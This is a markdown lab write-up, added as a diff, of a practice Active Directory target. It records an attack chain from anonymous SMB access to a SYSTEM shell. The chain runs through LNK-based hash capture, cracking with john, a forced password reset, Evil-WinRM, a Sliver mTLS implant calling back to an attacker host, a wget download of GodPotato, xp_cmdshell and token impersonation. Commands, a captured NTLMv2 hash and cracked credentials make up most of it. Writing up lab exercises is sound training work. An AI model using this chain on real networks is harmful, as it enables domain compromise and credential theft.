@@ -1,0 +1,500 @@
+# Share the Pain (AD)
+
+Scope: 
+
+**Objective:** You're a **penetration tester** on the **Hack Smarter Red Team**. Your mission is to infiltrate and seize control of the client's entire Active Directory environment. This isn't just a test; it's a full-scale assault to expose and exploit every vulnerability.
+
+**Initial Access:** For this engagement, you've been granted **direct network access** to the client's network. The door is open, but you're starting with **zero credentials**. From here, every move counts.
+
+**Execution:** Your objective is simple but demanding: **enumerate, exploit, and own.** Your ultimate goal is not just to get in, but to achieve a **full compromise**, elevating your privileges until you hold the keys to the entire domain.
+
+`target: 10.1.106.89`
+
+# Compromised Users
+
+```jsx
+bob.ross: 137Password123!@#
+```
+
+# Enumeration
+
+### NMAP
+
+```jsx
+PORT      STATE SERVICE
+53/tcp    open  domain
+88/tcp    open  kerberos-sec
+135/tcp   open  msrpc
+139/tcp   open  netbios-ssn
+389/tcp   open  ldap
+445/tcp   open  microsoft-ds
+464/tcp   open  kpasswd5
+593/tcp   open  http-rpc-epmap
+636/tcp   open  ldapssl
+3268/tcp  open  globalcatLDAP
+3269/tcp  open  globalcatLDAPssl
+3389/tcp  open  ms-wbt-server
+| rdp-ntlm-info: 
+|   Target_Name: HACK
+|   NetBIOS_Domain_Name: HACK
+|   NetBIOS_Computer_Name: DC01
+|   DNS_Domain_Name: hack.smarter
+|   DNS_Computer_Name: DC01.hack.smarter
+|   DNS_Tree_Name: hack.smarter
+|   Product_Version: 10.0.20348
+|_  System_Time: 2026-07-09T02:25:54+00:00
+| ssl-cert: Subject: commonName=DC01.hack.smarter
+| Not valid before: 2026-07-08T02:18:32
+|_Not valid after:  2027-01-07T02:18:32
+|_ssl-date: 2026-07-09T02:25:54+00:00; 0s from scanner time.
+5985/tcp  open  wsman
+9389/tcp  open  adws
+47001/tcp open  winrm
+49664/tcp open  unknown
+49665/tcp open  unknown
+49666/tcp open  unknown
+49667/tcp open  unknown
+49671/tcp open  unknown
+49672/tcp open  unknown
+49674/tcp open  unknown
+49677/tcp open  unknown
+49680/tcp open  unknown
+49717/tcp open  unknown
+49728/tcp open  unknown
+49897/tcp open  unknown
+
+```
+
+### SMB Anonymous
+
+We do have anonymous access to smb shares with write access: 
+
+```jsx
+nxc smb dc01.hack.smarter -u '' -p '' --shares
+SMB         10.1.106.89     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hack.smarter) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.1.106.89     445    DC01             [+] hack.smarter\: 
+SMB         10.1.106.89     445    DC01             [*] Enumerated shares
+SMB         10.1.106.89     445    DC01             Share           Permissions            Remark
+SMB         10.1.106.89     445    DC01             -----           -----------            ------
+SMB         10.1.106.89     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.106.89     445    DC01             C$                                     Default share
+SMB         10.1.106.89     445    DC01             IPC$                                   Remote IPC
+SMB         10.1.106.89     445    DC01             NETLOGON                               Logon server share 
+SMB         10.1.106.89     445    DC01             Share           READ,WRITE             
+SMB         10.1.106.89     445    DC01             SYSVOL                                 Logon server share 
+
+```
+
+Going to try and use the slinky tool from previous engagement to get a responder request. 
+
+Slinky Payload worked: 
+
+```jsx
+nxc smb hack.smarter -u '' -p '' -M slinky -o SERVER=10.200.69.183 SHARES=Share NAME=testfile1
+SMB         10.1.106.89     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hack.smarter) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.1.106.89     445    DC01             [+] hack.smarter\: 
+SMB         10.1.106.89     445    DC01             [*] Enumerated shares
+SMB         10.1.106.89     445    DC01             Share           Permissions            Remark
+SMB         10.1.106.89     445    DC01             -----           -----------            ------
+SMB         10.1.106.89     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.106.89     445    DC01             C$                                     Default share
+SMB         10.1.106.89     445    DC01             IPC$                                   Remote IPC
+SMB         10.1.106.89     445    DC01             NETLOGON                               Logon server share 
+SMB         10.1.106.89     445    DC01             Share           READ,WRITE             
+SMB         10.1.106.89     445    DC01             SYSVOL                                 Logon server share 
+SLINKY      10.1.106.89     445    DC01             [+] Found writable share: Share
+SLINKY      10.1.106.89     445    DC01             [+] Created LNK file on the Share share
+                                                                                                         
+```
+
+# exploitation
+
+### Compromising bob.ross
+
+Obtained a hash from responder, will use john to attempt to crack: 
+
+```jsx
+[SMB] NTLMv2-SSP Client   : 10.1.106.89
+[SMB] NTLMv2-SSP Username : HACK\bob.ross
+[SMB] NTLMv2-SSP Hash     : bob.ross::HACK:9a5babd98ed74fe4:CD2047E0EB1B7248A8CEA1A38F84D7BB:010100000000000000A23E69220FDD01D5CEA5A755CF869A0000000002000800440059003100450001001E00570049004E002D004400500045005400440033005900540039004F005A0004003400570049004E002D004400500045005400440033005900540039004F005A002E0044005900310045002E004C004F00430041004C000300140044005900310045002E004C004F00430041004C000500140044005900310045002E004C004F00430041004C000700080000A23E69220FDD01060004000200000008003000300000000000000001000000002000008093DB316B4DD4E92173FD63DB1897D05793C67AAA767B6A399BE6DE558003F80A001000000000000000000000000000000000000900240063006900660073002F00310030002E003200300030002E00360039002E003100380033000000000000000000    
+```
+
+Using the following syntax we got the password: 
+
+```jsx
+john --wordlist=/usr/share/wordlists/rockyou.txt bobross.txt
+137Password123!@# (bob.ross)  
+```
+
+Proof password works: 
+
+```jsx
+┌──(kali㉿kali)-[~/Desktop/labs/ShareThePain]
+└─$ nxc smb hack.smarter -u 'bob.ross' -p '137Password123!@#' --shares      
+SMB         10.1.106.89     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hack.smarter) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.1.106.89     445    DC01             [+] hack.smarter\bob.ross:137Password123!@# 
+SMB         10.1.106.89     445    DC01             [*] Enumerated shares
+SMB         10.1.106.89     445    DC01             Share           Permissions            Remark
+SMB         10.1.106.89     445    DC01             -----           -----------            ------
+SMB         10.1.106.89     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.106.89     445    DC01             C$                                     Default share
+SMB         10.1.106.89     445    DC01             IPC$            READ                   Remote IPC
+SMB         10.1.106.89     445    DC01             NETLOGON        READ                   Logon server share 
+SMB         10.1.106.89     445    DC01             Share           READ,WRITE             
+SMB         10.1.106.89     445    DC01             SYSVOL          READ                   Logon server share 
+
+```
+
+Pulling loot for bloodhound: 
+
+```jsx
+nxc ldap dc01.hack.smarter -u 'bob.ross' -p '137Password123!@#' --bloodhound --collection All --dns-server 10.1.106.89
+```
+
+Interesting perms for a user called alice.wonderland
+
+!image.png
+
+### Compromising alice.wonderland
+
+We were able to change the password for alice.wonderland
+
+Changing their password
+
+```jsx
+ net rpc password "alice.wonderland" "Password123" -U "hack.smarter"/'bob.ross'%'137Password123!@#' -S "dc01.hack.smarter"
+
+```
+
+Confirming auth: 
+
+```jsx
+nxc smb dc01.hack.smarter -u 'alice.wonderland' -p 'Password123' --shares
+SMB         10.1.106.89     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:hack.smarter) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.1.106.89     445    DC01             [+] hack.smarter\alice.wonderland:Password123 
+SMB         10.1.106.89     445    DC01             [*] Enumerated shares
+SMB         10.1.106.89     445    DC01             Share           Permissions            Remark
+SMB         10.1.106.89     445    DC01             -----           -----------            ------
+SMB         10.1.106.89     445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.106.89     445    DC01             C$                                     Default share
+SMB         10.1.106.89     445    DC01             IPC$            READ                   Remote IPC
+SMB         10.1.106.89     445    DC01             NETLOGON        READ                   Logon server share 
+SMB         10.1.106.89     445    DC01             Share           READ,WRITE             
+SMB         10.1.106.89     445    DC01             SYSVOL          READ                   Logon server share 
+```
+
+We see alice is apart of the RMM group so we will try to evil winrm and enumerate on the host machine
+
+!image.png
+
+Was able to remote in
+
+```jsx
+evil-winrm -i dc01.hack.smarter -u 'alice.wonderland' -p 'Password123'                     
+                                        
+Evil-WinRM shell v3.9
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\alice.wonderland\Documents> 
+```
+
+Downloaded user flag from desktop
+
+## Post exploitation escalation
+
+Basic privs
+
+```jsx
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== =======
+SeMachineAccountPrivilege     Add workstations to domain     Enabled
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
+
+```
+
+Checking the c:/
+
+```jsx
+*Evil-WinRM* PS C:\> dir -force
+    Directory: C:\
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+d--hs-          9/2/2025   7:33 PM                $Recycle.Bin
+d--hsl          9/2/2025   5:08 PM                Documents and Settings
+d-----          5/8/2021   1:20 AM                PerfLogs
+d-r---          9/5/2025   8:34 PM                Program Files
+d-----          9/3/2025   2:06 PM                Program Files (x86)
+d--h--          9/5/2025   8:44 PM                ProgramData
+d--hs-          9/2/2025   5:08 PM                Recovery
+d-----          7/8/2026   7:40 PM                Share
+d-----          9/3/2025   2:06 PM                SQL2019
+d--hs-          9/2/2025   6:31 PM                System Volume Information
+d-----          9/3/2025   2:01 PM                Temp
+d-r---          9/3/2025   2:54 PM                Users
+d-----          9/5/2025   8:46 PM                Windows
+-a-hs-          7/9/2026   4:28 PM          12288 DumpStack.log.tmp
+-a-hs-          7/9/2026   4:28 PM      738197504 pagefile.sys
+
+```
+
+-SQL 2019 looks interesting
+
+-unable to view the directory
+
+We can see that the sql database is listening locally for the machine: 
+
+```jsx
+*Evil-WinRM* PS C:\SQL2019> netstat -ano | findstr LISTENING
+
+```
+
+This is why we did not see mssql running on the port scan: 
+
+```jsx
+TCP    127.0.0.1:1433         0.0.0.0:0              LISTENING       4212
+```
+
+### using sliver to generate a connection
+
+Generating the payload: 
+
+```jsx
+sliver > generate --mtls 10.200.69.183:443 --save /home/kali/Desktop/labs/ShareThePain/pivot.exe windows
+```
+
+After generating the payload I setup a basic server to upload to the target machine. 
+
+```jsx
+python3 -m http.server 80
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+
+```
+
+Setting up our listener on sliver: (The jobs will show our listeners)
+
+```jsx
+127.0.0.1] sliver > mtls -L 10.200.69.183 -l 443
+
+[*] Starting mTLS listener ...
+
+[*] Successfully started job #1
+
+[127.0.0.1] sliver > jobs
+
+ ID   Name   Protocol   Port   Domains 
+==== ====== ========== ====== =========
+ 1    mtls   tcp        443            
+```
+
+Running our implant on victim: 
+
+```jsx
+*Evil-WinRM* PS C:\Users\alice.wonderland\Documents> ./pivot.exe
+```
+
+On listening device we have our session: 
+
+```jsx
+[*] Session 27d1d75b DETERMINED_AUTHORITY - 10.1.106.89:49957 (DC01) - windows/amd64 - Thu, 09 Jul 2026 18:59:03 CDT
+```
+
+Interacting with our session: 
+
+```jsx
+[127.0.0.1] sliver > sessions
+
+ ID         Name                   Transport   Remote Address      Hostname   Username                Process (PID)                                         Integrity   Operating System   Locale   Last Message                              Health  
+========== ====================== =========== =================== ========== ======================= ===================================================== =========== ================== ======== ========================================= =========
+ 27d1d75b   DETERMINED_AUTHORITY   mtls        10.1.106.89:49957   DC01       HACK\alice.wonderland   C:\Users\alice.wonderland\Documents\pivot.exe (364)   -           windows/amd64      en-US    Thu Jul  9 18:59:03 CDT 2026 (1m0s ago)   [ALIVE] 
+
+[127.0.0.1] sliver > sessions -i 27d1d75b 
+
+[*] Active session DETERMINED_AUTHORITY (27d1d75b)
+
+[127.0.0.1] sliver (DETERMINED_AUTHORITY) > whoami
+
+Logon ID: HACK\alice.wonderland
+[*] Current Token ID: HACK\alice.wonderland
+
+```
+
+Starting our listener on the victim machine via slivers cli: 
+
+```jsx
+[127.0.0.1] sliver (DETERMINED_AUTHORITY) > socks5 start
+
+[*] Started SOCKS5 127.0.0.1 1081  
+⚠️  In-band SOCKS proxies can be a little unstable depending on protocol
+```
+
+now we goto our /etc/proxychains.conf and edit the proxys port at the bottom of the document to match what sliver started and make sure to change from socks4 to 5 in that conf file.: 
+
+```jsx
+sudo nano /etc/proxychains4.conf 
+```
+
+Now that that is configured, we can use impacket-mssqlclient to make that connection appending proxy chains to it. 
+
+```jsx
+proxychains -q impacket-mssqlclient 'hack.smarter'/'alice.wonderland':'Password123'@127.0.0.1 -windows-auth
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed database context to 'master'.
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server 2019 RTM (15.0.2000)
+[!] Press help for extra shell commands
+SQL (HACK\alice.wonderland  dbo@master)> 
+
+```
+
+enumerating using xp_cmdshell which allows use of cmd commands: 
+
+```jsx
+SQL (HACK\alice.wonderland  dbo@master)> xp_cmdshell whoami
+output                        
+---------------------------   
+nt service\mssql$sqlexpress   
+NULL        
+```
+
+Checking privs in mssql: 
+
+```jsx
+SQL (HACK\alice.wonderland  dbo@master)> xp_cmdshell whoami /priv
+output                                                                             
+--------------------------------------------------------------------------------   
+NULL                                                                               
+PRIVILEGES INFORMATION                                                             
+----------------------                                                             
+NULL                                                                               
+Privilege Name                Description                               State      
+============================= ========================================= ========   
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled   
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled   
+SeMachineAccountPrivilege     Add workstations to domain                Disabled   
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled    
+SeManageVolumePrivilege       Perform volume maintenance tasks          Enabled    
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled    
+SeCreateGlobalPrivilege       Create global objects                     Enabled    
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled   
+```
+
+With the SeImpersonatePriv we can use a tool/attack called god potato: https://github.com/BeichenDream/GodPotato/releases/tag/V1.20
+
+Getting and running god potato: 
+
+```jsx
+*Evil-WinRM* PS C:\Users\alice.wonderland\Documents> cd c:\Temp\
+*Evil-WinRM* PS C:\Temp> wget http://10.200.69.183/GodPotato-NET4.exe -o godpotato.exe
+*Evil-WinRM* PS C:\Temp> dir
+
+    Directory: C:\Temp
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----          7/9/2026   5:32 PM          57344 godpotato.exe
+-a----          9/3/2025   2:01 PM        6379936 SQLEXPRESS.exe
+
+*Evil-WinRM* PS C:\Temp> ./godpotato.exe -cmd "cmd /c whoami"
+[*] CombaseModule: 0x140709986369536
+[*] DispatchTable: 0x140709988960120
+[*] UseProtseqFunction: 0x140709988252464
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] CreateNamedPipe \\.\pipe\df5810f2-6c8e-4471-82c8-eaceea1edd7f\pipe\epmapper
+[*] Trigger RPCSS
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 00005402-1840-ffff-5e4a-f7a5e3645a7e
+[*] DCOM obj OXID: 0x3cce554e5e3ed745
+[*] DCOM obj OID: 0x87b13925c01d9285
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
+[*] Marshal Object bytes len: 100
+[*] UnMarshal Object
+[*] Pipe Connected!
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[*] CurrentsImpersonationLevel: Identification
+[*] Start Search System Token
+[*] Find System Token : False
+[*] UnmarshalObject: 0x80070776
+[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE
+[!] Cannot create process Win32Error:1314
+*Evil-WinRM* PS C:\Temp> 
+
+```
+
+This is complex but we need to run godpotato as the sqlservice user. So we moved the original pivot.exe that we created with sliver to our temp directory and then went into mssql to run it to create a new session as the mssql user. 
+
+```jsx
+
+*Evil-WinRM* PS C:\users\alice.wonderland\Documents> cp pivot.exe C:\temp\
+*Evil-WinRM* PS C:\users\alice.wonderland\Documents> cd C:\Temp
+*Evil-WinRM* PS C:\Temp> dir
+
+    Directory: C:\Temp
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----          7/9/2026   5:32 PM          57344 godpotato.exe
+-a----          7/9/2026   4:57 PM       34730496 pivot.exe
+-a----          9/3/2025   2:01 PM        6379936 SQLEXPRESS.exe
+
+*Evil-WinRM* PS C:\Temp> whoami
+hack\alice.wonderland
+*Evil-WinRM* PS C:\Temp> dir
+
+    Directory: C:\Temp
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----          7/9/2026   5:32 PM          57344 godpotato.exe
+-a----          7/9/2026   4:57 PM       34730496 pivot.exe
+-a----          9/3/2025   2:01 PM        6379936 SQLEXPRESS.exe
+
+```
+
+Running the shell as sqlexpress: 
+
+```jsx
+proxychains -q impacket-mssqlclient 'hack.smarter'/'alice.wonderland':'Password123'@127.0.0.1 -windows-auth
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Encryption required, switching to TLS
+[*] ENVCHANGE(DATABASE): Old Value: master, New Value: master
+[*] ENVCHANGE(LANGUAGE): Old Value: , New Value: us_english
+[*] ENVCHANGE(PACKETSIZE): Old Value: 4096, New Value: 16192
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed database context to 'master'.
+[*] INFO(DC01\SQLEXPRESS): Line 1: Changed language setting to us_english.
+[*] ACK: Result: 1 - Microsoft SQL Server 2019 RTM (15.0.2000)
+[!] Press help for extra shell commands
+SQL (HACK\alice.wonderland  dbo@master)> xp_cmdshell C:\temp\pivot.exe
+
+```
+
+after entering the sessions I started a shell envi: 
+
+```jsx
+[127.0.0.1] sliver (DETERMINED_AUTHORITY) > shell
+```
+
+Now, to get nt authority we can run the godpotato with the syntax using smd to execute again, our pivot.exe. This will then create a session as the ntauthoritity. 
+
+```jsx
+C:\temp> ./GodPotato.exe -cmd "cmd /c c:\Temp\pivot.exe"
+```
+
+Got the nt auth shell:
